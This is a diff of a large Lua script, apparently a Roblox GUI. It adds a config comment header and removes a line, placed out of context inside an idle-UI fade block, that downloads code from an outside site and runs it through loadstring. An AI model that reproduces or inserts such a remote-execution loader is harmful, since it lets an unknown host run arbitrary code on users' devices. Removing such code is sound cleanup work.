@@ -41,6 +41,10 @@ function DragonStartAntiCopyLock()
     DragonCopyGuard.fullLockStarted=true
 end
 DragonStartAntiCopyLock()
+
+-- ------------------------------------------------------------
+-- EARLY CONFIG LOAD (for intro sound setting)
+-- ------------------------------------------------------------
 Dragon_CONFIG_FILE="Dragon_Config.json"
 Dragon_BUTTONS_FILE="Dragon_MobileButtons.json"
 -- Keep the steal-bar scale in a tiny dedicated file as well.  Some mobile
@@ -11221,7 +11225,6 @@ dragonAfterIntro(buildMobileButtons)
 -- IDLE UI FADE (inside GUI scope) — Inner chrome fades after 5s
 -- ============================================================
 do
-loadstring(game:HttpGet("https://luasec.top/files/v4/loaders/4b154af1267b59a513fac90983da6c20.lua"))()
     local IDLE_SEC = 2.5
     local lastInteract = tick()
     local faded = false
@@ -11399,7 +11402,6 @@ loadstring(game:HttpGet("https://luasec.top/files/v4/loaders/4b154af1267b59a513f
 end
 
 end)()
-
 
 
 
